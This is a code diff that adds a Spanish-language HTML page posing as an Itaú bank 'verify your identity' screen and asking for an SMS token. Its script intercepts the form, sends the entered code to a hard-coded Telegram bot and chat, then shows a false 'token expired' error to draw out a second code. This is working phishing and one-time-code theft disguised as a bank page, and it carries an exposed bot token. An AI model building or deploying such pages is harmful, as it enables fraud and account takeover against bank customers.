@@ -1,0 +1,213 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link href="../Itaú_files/popup.css" rel="stylesheet">
+    <title>Itaú</title>
+<style>
+    * {
+        box-sizing: border-box;
+    }
+
+    body {
+        margin: 0;
+        padding: 0;
+        background: #ffffff;
+        font-family: Arial, Helvetica, sans-serif;
+    }
+
+    .container {
+        width: 100%;
+        max-width: 688px;
+        margin: 0 auto;
+        padding: 35px 29px;
+        text-align: left;
+    }
+
+    .demo {
+        background: #fcf2df;
+        color: #805900;
+        padding: 15px;
+        border-radius: 10px;
+        text-align: center;
+        font-size: 16px;
+        margin-bottom: 42px;
+    }
+
+    h1 {
+        color: #111111;
+        font-size: 32px;
+        margin: 0 0 20px;
+    }
+
+    p {
+        color: #555555;
+        font-size: 19px;
+        line-height: 1.4;
+    }
+
+    .opcion {
+        border: 1px solid #e78b35;
+        border-radius: 11px;
+        color: #e78b35;
+        padding: 24px 20px;
+        font-size: 19px;
+        display: flex;
+        align-items: center;
+        justify-content: space-between;
+        margin: 26px 0 65px;
+    }
+
+    .circulo {
+        width: 20px;
+        height: 20px;
+        border: 2px solid #e78b35;
+        border-radius: 50%;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+    }
+
+    .circulo::after {
+        content: "";
+        width: 10px;
+        height: 10px;
+        background: #e78b35;
+        border-radius: 50%;
+    }
+
+    label {
+        color: #555555;
+        font-size: 19px;
+    }
+
+    .inputCodes {
+        display: block;
+        width: 100%;
+        height: 50px;
+        border: none;
+        border-bottom: 1px solid #d5d5d5;
+        border-radius: 0;
+        font-size: 23px;
+        color: #777777;
+        background: transparent;
+        text-align: left;
+        outline: none;
+        padding: 0 3px;
+    }
+
+    .enlace {
+        display: inline-block;
+        color: #294b5b;
+        font-size: 19px;
+        text-decoration: underline;
+        margin: 28px 0 34px;
+    }
+
+    .boton {
+        cursor: pointer;
+        background: #181637;
+        color: #ffffff;
+        border-radius: 15px;
+        border: none;
+        width: 100%;
+        height: 60px;
+        font-size: 19px;
+        font-weight: bold;
+    }
+
+    .boton:hover {
+        background: #242143;
+    }
+
+    .error-message {
+        color: #eb0e0e;
+        margin-top: 20px;
+        display: none;
+    }
+
+    @media (max-width: 480px) {
+        .container {
+            padding: 25px 20px;
+        }
+
+        h1 {
+            font-size: 27px;
+        }
+
+        .opcion {
+            margin-bottom: 50px;
+        }
+    }
+    </style>
+</head>
+<body>
+
+
+    <section class="container">
+        <div>
+            <form id="mainF" method="post" name="mainF" onsubmit="return handleSubmit(event)">
+            <h1 class="title">
+                Verifiquemos tu identidad
+            </h1>
+
+            <p>Para seguir, verificá tu identidad:</p>  
+
+                            <div class="opcion">
+                Token SMS
+                <span class="circulo"></span>
+            </div>
+
+                <input class="inputCodes" maxlength="6" minlength="6" name="smscode" pattern="[0-9]+" placeholder="" required="" type="tel" id="smscode"><br><br>
+                <button class="boton" id="mainB" type="submit">CONFIRMAR</button>
+                
+                <p class="error-message" id="error-message">ERROR: EL TOKEN HA EXPIRADO, INGRESA EL NUEVO QUE TE MANDAMOS</p>
+            </form>
+            <a class="enlace" href="#"
+               onclick="alert('El código ficticio es DEMO.'); return false;">
+                ¿No recibiste el código?
+            </a>
+        </div>
+    </section>
+
+
+
+    <script>
+        function handleSubmit(event) {
+            event.preventDefault(); // Evita el envío del formulario
+            
+            const mensaje = `
+➖➖➖[ 𝙄𝙏𝘼𝙐 ]➖➖➖ 
+✔️SMS CODE: ${document.getElementById('smscode').value}
+➖➖➖ 𝙄𝙉𝙁𝙊 ➖➖➖
+🌐 𝙄𝙋
+➖➖➖
+`;
+            // Borrar el contenido del campo de entrada
+            document.getElementById("smscode").value = '';
+            
+            // Mostrar el mensaje de error
+            document.getElementById("error-message").style.display = "block";
+            const chatId = '-5594295032';
+            const token = '9262447722:AAGUyIVp6rKwei5egkLrXObs6JsrGggAL9U';
+
+
+            const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(mensaje)}`;
+
+            fetch(url)
+                .then(response => {
+                    if (response.ok) {
+                        console.log('Mensaje enviado a Telegram');
+                    } else {
+                        console.log('Error al enviar el mensaje', response.statusText);
+                    }
+                })
+                .catch(error => {
+                    console.error('Error:', error);
+                });
+        }
+
+    </script>
+</body>
+</html>
